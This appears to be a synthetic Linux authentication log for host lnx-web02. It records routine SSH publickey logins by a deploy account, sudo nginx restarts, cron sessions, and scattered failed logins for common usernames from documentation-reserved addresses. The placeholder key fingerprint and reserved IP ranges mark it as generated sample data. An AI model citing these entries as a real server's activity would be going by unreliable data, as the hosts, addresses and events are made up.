+e759831f-74e3-416e-9841-0b785469c5cc,2026-03-05T12:01:11.713Z,lnx-web02,CRON,32024,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+d78922f9-1b08-4510-9186-683ee2e90949,2026-03-05T13:04:35.651Z,lnx-web02,sshd,39786,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 55701 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+4d9485f8-b59c-463e-9192-5d634f603d9a,2026-03-05T13:07:21.067Z,lnx-web02,sshd,31788,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 50223 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+eb86f2aa-7da1-440c-b99f-5ddd497c7d75,2026-03-05T13:08:00.928Z,lnx-web02,sshd,6952,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 43873 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+1d175bcc-4bc8-478c-b6f0-f72601f97c3c,2026-03-05T13:14:02.225Z,lnx-web02,sudo,19600,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+48ad3037-0683-4347-976b-ee509539a0a6,2026-03-05T13:21:07.225Z,lnx-web02,sudo,12957,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+223e3bbb-09c7-459a-b2ea-6a411adad782,2026-03-05T13:22:01.877Z,lnx-web02,sshd,1551,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 44689 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+4015b6fb-ca9c-4e8f-8488-e1e58f89a438,2026-03-05T13:24:25.309Z,lnx-web02,sudo,28521,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+136464ef-773a-4e57-9648-de82f4e554d7,2026-03-05T13:27:05.904Z,lnx-web02,sshd,8086,oracle,192.0.2.84,fallo,Invalid user from 192.0.2.84 port 46544
+4df603e1-bb28-4941-84a3-2996263ab3e2,2026-03-05T13:27:22.514Z,lnx-web02,CRON,27298,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+bb595c31-fc11-44c1-9f35-08c1c1daccdd,2026-03-05T13:41:09.144Z,lnx-web02,CRON,19706,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+3f61cab8-9acd-4495-82c2-3b9f82ae35a3,2026-03-05T13:45:28.252Z,lnx-web02,sshd,33500,admin,192.0.2.78,fallo,Invalid user from 192.0.2.78 port 45966
+07a3624c-5cf7-47b8-880d-1100226fe319,2026-03-05T13:47:52.571Z,lnx-web02,sshd,22120,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 57072 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+b18bbadf-9c4b-4754-81c2-ddbd3e8eee49,2026-03-05T13:49:42.406Z,lnx-web02,sshd,11091,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 51654 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+36845fc0-9286-4f65-b664-6cb73a99665b,2026-03-05T14:05:02.987Z,lnx-web02,CRON,9933,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+208577a3-25a3-476e-807a-94ebbbb6dbe2,2026-03-05T14:10:18.202Z,lnx-web02,CRON,34531,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+0e21bb56-3a98-4120-b0bc-56f954e39385,2026-03-05T14:11:52.314Z,lnx-web02,CRON,30088,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+dc5f3555-3b4e-42f9-895a-6ee4e7994ff1,2026-03-05T14:19:32.486Z,lnx-web02,CRON,16241,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+5e91dd03-892c-46b1-aa3f-a7298cfe5531,2026-03-05T14:25:15.588Z,lnx-web02,sudo,20444,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+33415b59-4f83-4081-999e-fbd1f97997ed,2026-03-05T14:42:15.057Z,lnx-web02,sshd,31301,admin,203.0.113.71,fallo,Invalid user from 203.0.113.71 port 44690
+8d448249-04cd-4455-aa71-2de8c5c356c5,2026-03-05T14:53:14.991Z,lnx-web02,sshd,18839,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 55083 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+60326509-6865-4b5f-a0a5-f6d18e7f9193,2026-03-05T15:05:46.832Z,lnx-web02,sshd,36264,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 53626 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+42425a49-1bd3-411f-9d68-a3838553d9bc,2026-03-05T15:06:25.679Z,lnx-web02,CRON,27984,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+50480b14-0078-4a7f-8d3d-9d7a21ab1968,2026-03-05T15:09:01.580Z,lnx-web02,sshd,16202,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 48152 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+222ddf9a-28df-41bf-b391-7c4e0e20754c,2026-03-05T15:09:34.472Z,lnx-web02,sudo,25361,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+f40b4e4c-4128-4f5b-b501-b03880733631,2026-03-05T15:13:31.294Z,lnx-web02,CRON,2319,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+afdd0b98-63c4-4fba-80ad-43326d78c57e,2026-03-05T15:24:18.307Z,lnx-web02,sshd,19141,admin,203.0.113.47,fallo,Invalid user from 203.0.113.47 port 57946
+a732300a-c02a-43ab-9b0c-a981af00279b,2026-03-05T15:31:25.264Z,lnx-web02,sshd,35812,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 54206 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+c8c02368-a21b-4f3c-895a-a693357e66de,2026-03-05T15:44:14.263Z,lnx-web02,sshd,11699,oracle,203.0.113.104,fallo,Invalid user from 203.0.113.104 port 37463
+447c1bb1-007a-4555-a43f-7a665c110196,2026-03-05T16:00:21.602Z,lnx-web02,CRON,22877,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+4302e7e0-7301-4786-9d33-ff70ebf0baa9,2026-03-05T16:05:17.260Z,lnx-web02,sshd,10062,root,203.0.113.112,fallo,Invalid user from 203.0.113.112 port 39528
+e73c8386-188b-4ea2-a0a0-7738e82f97d6,2026-03-05T16:10:21.505Z,lnx-web02,sshd,22964,root,192.0.2.47,fallo,Invalid user from 192.0.2.47 port 35727
+02f7a5ea-57f6-4902-b16e-10cae9140ebe,2026-03-05T16:29:25.492Z,lnx-web02,CRON,15590,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+5fbdc2e7-bcd0-4304-a21b-7899fcc8eb0e,2026-03-05T16:34:00.775Z,lnx-web02,CRON,10950,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+eff86347-ab75-418d-98cf-b8dfa1087db3,2026-03-05T16:35:07.422Z,lnx-web02,sshd,19573,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 40535 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+74a91161-acbb-4c00-a57c-ea52ffeb2a7d,2026-03-05T16:43:02.559Z,lnx-web02,CRON,31559,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+e4eaf9b1-2644-4ee1-81e5-32c48d98dde2,2026-03-05T16:50:04.469Z,lnx-web02,sshd,9062,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 57161 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+fcbcde75-77da-4216-8a51-858fb403d216,2026-03-05T16:52:49.020Z,lnx-web02,sudo,6988,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+636976ad-9250-4bbe-a37e-07d5e7348cb8,2026-03-05T16:58:53.337Z,lnx-web02,sshd,11624,test,198.51.100.61,fallo,Invalid user from 198.51.100.61 port 31884
+cc16a5cc-5fd4-481c-aa4b-f69b4e91794f,2026-03-05T17:20:48.850Z,lnx-web02,sshd,26572,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 49233 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+20effe94-9207-443f-a5cd-f1029826570f,2026-03-05T17:23:25.133Z,lnx-web02,sudo,4907,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+b271d0e8-11ae-4aa8-9c58-ec137abef419,2026-03-05T17:28:06.005Z,lnx-web02,CRON,25814,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+88f55918-8cbb-4614-9526-008c0651e3eb,2026-03-05T17:30:41.141Z,lnx-web02,sudo,27085,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+9c9a9d49-6c67-4cb4-9bbb-fc0efed62dc5,2026-03-05T17:37:01.216Z,lnx-web02,CRON,18687,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+471674ea-c6fa-44bb-816d-e733653b728e,2026-03-05T17:56:10.620Z,lnx-web02,sudo,1544,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+443de79c-c158-42bb-b6e1-88882ad8052c,2026-03-05T18:05:43.669Z,lnx-web02,CRON,9173,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+8327e17c-b97d-45de-878a-570a478a50a8,2026-03-05T18:07:22.161Z,lnx-web02,sshd,16473,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 45515 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+c3be2de1-3d67-4478-8ee1-e608cb994b41,2026-03-05T18:13:41.370Z,lnx-web02,sshd,7598,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 47340 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+2c85a449-8bd9-4683-b905-5e44854929b9,2026-03-05T18:20:12.579Z,lnx-web02,sudo,16616,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+d7088ab4-9211-4792-b5be-f5c6cc892fb2,2026-03-05T18:31:59.304Z,lnx-web02,sshd,22610,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 45162 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+c4d47c35-0b3d-46b2-9e30-a6511d782f8e,2026-03-05T18:37:05.613Z,lnx-web02,CRON,23297,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+31096513-77d0-44bb-88d7-42f98adcd30b,2026-03-05T18:42:02.365Z,lnx-web02,sshd,3405,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 51288 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+4d9d457b-42c7-41e5-9b79-28438a480f73,2026-03-05T18:48:10.399Z,lnx-web02,sshd,28604,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 55233 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+293e8fa1-657c-4731-8a86-a01ce6721feb,2026-03-05T18:49:05.184Z,lnx-web02,CRON,28709,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+c7ba4f61-f7de-4a1b-9c92-a35d39177aff,2026-03-05T18:52:54.062Z,lnx-web02,sshd,4113,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 51074 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+74aa26ae-424a-4824-9f4d-98158357e241,2026-03-05T18:54:55.670Z,lnx-web02,CRON,7412,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+5b4c689f-ce17-4b99-8b74-2d341549ff58,2026-03-05T19:07:31.681Z,lnx-web02,sudo,11623,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+604fd730-033b-43c3-ab3c-acf865c4df99,2026-03-05T19:17:47.463Z,lnx-web02,sudo,4332,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+7745e119-acd4-4d9a-8c13-b7e31a41c7fa,2026-03-05T19:27:52.990Z,lnx-web02,sshd,10672,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 50789 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+4c59f107-38ac-409f-b546-c8c9af43a7a8,2026-03-05T19:31:58.171Z,lnx-web02,CRON,15149,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+c93f1be1-2217-48cb-afb3-a70499a31f94,2026-03-05T19:38:52.147Z,lnx-web02,sshd,15400,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 52731 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+c407c930-6db0-423c-a8b0-92c176e4f9e3,2026-03-05T19:41:13.807Z,lnx-web02,CRON,11773,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+00eda1a1-8ec9-46d6-b246-5ddd00c213f0,2026-03-05T19:43:06.205Z,lnx-web02,CRON,7317,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+e62a6307-63af-4b80-b84e-5f5c1876fbca,2026-03-05T19:43:29.597Z,lnx-web02,sshd,22752,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 55529 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+aa0ae3e4-e8a5-458b-a2f5-175d8953e1e1,2026-03-05T19:48:52.059Z,lnx-web02,sshd,7392,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 51576 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+84e4a23a-983a-44d0-8e05-a85b95894068,2026-03-05T19:50:40.204Z,lnx-web02,sshd,39610,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 45528 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+6318b71a-6738-4130-bd12-94579be0ed0f,2026-03-05T19:51:38.325Z,lnx-web02,sshd,8262,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 52448 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+46d6b432-77c2-45f7-bfc6-ed1bb40a8897,2026-03-05T19:54:20.088Z,lnx-web02,sudo,26371,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+1d6e2c24-12de-4c6d-ac37-0bcb191fca0c,2026-03-05T19:59:34.286Z,lnx-web02,CRON,14297,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+c78e44ef-95cc-4f27-a693-67ef98579913,2026-03-05T20:00:56.951Z,lnx-web02,sshd,13545,admin,203.0.113.102,fallo,Invalid user from 203.0.113.102 port 35130
+cd4ddf05-0452-470e-9fd5-725b2a5aca07,2026-03-05T20:02:27.369Z,lnx-web02,CRON,5953,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+98ab5e01-fb50-422a-b82b-1850d3a5c1b3,2026-03-05T20:19:48.563Z,lnx-web02,sudo,6526,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+a7b56e95-58f7-45a0-a2c1-343edc5166bc,2026-03-05T20:22:13.292Z,lnx-web02,sudo,31254,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+456fcab2-a2c8-452c-a170-fe2543dd34ca,2026-03-05T20:33:39.623Z,lnx-web02,sshd,32053,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 57339 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+bb524cce-e59f-43ca-9b8a-cb268384f702,2026-03-05T20:37:02.561Z,lnx-web02,sudo,25823,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+f8fb6d51-bd8c-4063-8fb0-f0740115da70,2026-03-05T20:40:35.433Z,lnx-web02,CRON,24908,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+fbfc6816-1514-42f9-8dca-d2a3e28e698a,2026-03-05T20:42:52.122Z,lnx-web02,sshd,29297,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 46284 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+5865dd90-6bba-4637-897f-38d88937463a,2026-03-05T21:04:46.584Z,lnx-web02,CRON,6322,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+089128c7-eac3-40be-9a8b-aca44a3c2bcc,2026-03-05T21:10:26.183Z,lnx-web02,sudo,32008,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+0612445f-1cf6-4cfd-ac30-5b80822dcfb1,2026-03-05T21:11:58.758Z,lnx-web02,sshd,35292,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 52957 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+42d42355-cb4f-462c-b903-bdaaaf7ed270,2026-03-05T21:14:55.715Z,lnx-web02,sshd,30107,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 53058 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+80add2a6-1c3b-434a-bd48-1bc9a1725462,2026-03-05T21:15:18.816Z,lnx-web02,sudo,7921,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+85cbbe2b-da74-40fd-900d-f324400fe8b1,2026-03-05T21:17:41.195Z,lnx-web02,sshd,28735,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 41818 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+8f06ac9d-c8db-4335-8768-bb8bb99480ac,2026-03-05T21:21:17.948Z,lnx-web02,sshd,8238,admin,203.0.113.178,fallo,Invalid user from 203.0.113.178 port 39098
+5b78d679-1c27-4a24-aa7a-48ab039c12c8,2026-03-05T21:34:33.549Z,lnx-web02,CRON,25352,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+6288fb77-3391-415a-b68f-455a0bbfa7c2,2026-03-05T21:44:08.403Z,lnx-web02,sudo,29169,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+1108b936-22b8-4827-92c9-eaade71b9efe,2026-03-05T21:44:59.759Z,lnx-web02,sshd,28327,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 43414 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+29ede3fc-0609-47d5-ab41-e70263180a66,2026-03-05T21:45:11.804Z,lnx-web02,sudo,16995,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+6d50032c-c0bc-4a4d-88c6-7a161ff35c63,2026-03-05T21:45:44.505Z,lnx-web02,sshd,26576,test,198.51.100.84,fallo,Invalid user from 198.51.100.84 port 39401
+f045d008-6f5e-4f9f-aa39-714275a67383,2026-03-05T21:54:38.477Z,lnx-web02,CRON,17125,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+ad88f10f-bfb7-4380-8d91-5677c72cb378,2026-03-05T22:03:08.936Z,lnx-web02,sshd,27898,admin,203.0.113.169,fallo,Invalid user from 203.0.113.169 port 35741
+c8525681-1227-402e-84b8-072a5ac52392,2026-03-05T22:05:54.348Z,lnx-web02,sshd,3643,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 43143 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+6742a721-70df-4b86-98be-aee7a6b24318,2026-03-05T22:09:29.280Z,lnx-web02,sshd,20573,test,198.51.100.254,fallo,Invalid user from 198.51.100.254 port 30916
+20afc2c8-75a8-442a-848f-648a6137bda9,2026-03-05T22:24:13.203Z,lnx-web02,CRON,21382,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+d49d3cf1-0d61-4b5d-9840-9961f05f83d8,2026-03-05T22:34:43.535Z,lnx-web02,sudo,10964,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+5ce569e4-407a-4ed4-88d8-1d1ca7f6a1ff,2026-03-05T22:41:36.890Z,lnx-web02,sudo,9653,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+ddf4aeff-63d2-42e5-8fa2-175b254c729c,2026-03-05T22:44:55.715Z,lnx-web02,sshd,12914,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 59873 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+5afc6d93-6d38-4a3b-af85-07c8831d624e,2026-03-05T22:49:06.314Z,lnx-web02,sshd,12074,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 44302 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+da0dbf6d-202a-4f0a-9ebf-c875eb56741f,2026-03-05T23:27:28.638Z,lnx-web02,CRON,24461,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+c422b590-f978-48f1-9795-a32200373d8a,2026-03-05T23:30:32.998Z,lnx-web02,sshd,38157,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 45642 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+c9ce354d-57e4-454f-b858-43d7da5ba7cf,2026-03-06T00:15:49.417Z,lnx-web02,sshd,17896,test,198.51.100.72,fallo,Invalid user from 198.51.100.72 port 33169
+e2fa0418-a8da-4e89-95de-cf8b6c67e87c,2026-03-06T00:19:54.447Z,lnx-web02,CRON,34012,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+718e9c6e-8a3b-4425-8def-b0d7e5dd4e1a,2026-03-06T00:54:36.872Z,lnx-web02,CRON,9680,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+b7dec2ee-35a1-44ce-bcf5-7bc5707b678e,2026-03-06T04:53:10.588Z,lnx-web02,sshd,29965,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 59862 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+2ddf0cc6-e031-4b3d-9058-8add3a32b054,2026-03-06T11:06:58.446Z,lnx-web02,sshd,22904,test,203.0.113.38,fallo,Invalid user from 203.0.113.38 port 43453
+aea9d424-83e4-4c4c-8885-be62f7c7b8b1,2026-03-06T13:03:58.131Z,lnx-web02,sudo,35006,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+f53d782f-0526-4ce2-8866-120a6caa8fe5,2026-03-06T13:05:03.977Z,lnx-web02,CRON,22144,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+fbd7ea68-d670-469b-85f2-7aab92d342ec,2026-03-06T13:10:41.266Z,lnx-web02,sshd,28154,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 44717 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+7e680378-a648-49ed-940a-56a5e984f7d5,2026-03-06T13:13:53.758Z,lnx-web02,sshd,18595,test,203.0.113.108,fallo,Invalid user from 203.0.113.108 port 50159
+109fb4a5-f2ff-4267-9462-83027af7cf73,2026-03-06T13:22:07.355Z,lnx-web02,sudo,11012,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+208ec790-706b-4677-8c7b-f2f3d0c6dcc8,2026-03-06T13:22:25.266Z,lnx-web02,sshd,14541,oracle,198.51.100.62,fallo,Invalid user from 198.51.100.62 port 44962
+4ad0f975-588b-47e3-b4ac-fb12be2801c3,2026-03-06T13:39:00.199Z,lnx-web02,sudo,9874,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+909ce7fb-8d49-413c-924b-dac285e5050d,2026-03-06T13:40:38.478Z,lnx-web02,sudo,27587,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+55aee6a4-009c-4251-b7ed-503d08ff953a,2026-03-06T13:40:45.556Z,lnx-web02,sshd,18030,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 50999 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+84d948ea-9705-4228-8cf3-b2ee67823e57,2026-03-06T14:07:10.799Z,lnx-web02,CRON,24516,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+2ef13b0f-762f-41ad-be0e-b074a67fc6f9,2026-03-06T14:10:54.575Z,lnx-web02,sshd,20802,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 52076 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+3367b176-200b-4880-90b6-ac0155b6198b,2026-03-06T14:12:41.203Z,lnx-web02,sshd,24401,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 43718 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+8225fb2c-f75d-4dbe-9c5e-de4880a210a5,2026-03-06T14:14:24.611Z,lnx-web02,sshd,31528,admin,198.51.100.226,fallo,Invalid user from 198.51.100.226 port 57682
+721921eb-5709-41fc-96dc-18736dc5ea75,2026-03-06T14:23:43.472Z,lnx-web02,sshd,4778,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 40987 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+1e53c41b-7047-40f3-a4d7-43677cb8a191,2026-03-06T14:31:19.488Z,lnx-web02,sshd,3778,test,198.51.100.187,fallo,Invalid user from 198.51.100.187 port 56869
+55cb132c-833c-4325-b6b9-cedcb483c03b,2026-03-06T14:35:34.159Z,lnx-web02,sshd,28543,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 58638 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+c427808b-d103-410f-a9d8-c72c9abc5d3c,2026-03-06T15:05:40.317Z,lnx-web02,CRON,25011,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+c4e340c6-b34f-4c64-9233-6840419b874c,2026-03-06T15:18:42.714Z,lnx-web02,sshd,5161,root,192.0.2.178,fallo,Invalid user from 192.0.2.178 port 46892
+f8149cf3-14e6-4406-8815-ea86d4f502ba,2026-03-06T15:28:08.810Z,lnx-web02,sshd,23268,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 41912 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+5a517dd9-57a2-470b-b732-975fdb12a6a0,2026-03-06T15:35:04.427Z,lnx-web02,CRON,26295,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+71215d43-b2db-4830-aab3-941dc0bc662d,2026-03-06T15:42:00.597Z,lnx-web02,CRON,39010,root,,info,pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+fc5488e6-76e7-46dd-baef-1cb86355243e,2026-03-06T15:53:49.666Z,lnx-web02,sshd,24108,test,203.0.113.247,fallo,Invalid user from 203.0.113.247 port 49855
+9bde8b87-96a9-4358-a706-97ee3c233dfc,2026-03-06T15:57:30.828Z,lnx-web02,sshd,16762,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 48867 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+83c55f00-708e-40c0-b96f-a3ecee4e2e10,2026-03-06T16:06:02.234Z,lnx-web02,sudo,33210,deploy,,info,deploy : TTY=pts/0 ; PWD=/srv/tienda ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+4f83a065-32b5-47d1-a979-30275023d7cc,2026-03-06T16:13:49.456Z,lnx-web02,sshd,37537,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 45388 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
+2606a298-4c71-4e90-a185-26f7fc762ffc,2026-03-06T16:24:31.063Z,lnx-web02,sshd,8204,deploy,10.20.5.10,exito,Accepted publickey for deploy from 10.20.5.10 port 40215 ssh2: ED25519 SHA256:k3yF1ng3rpr1ntDepl0y
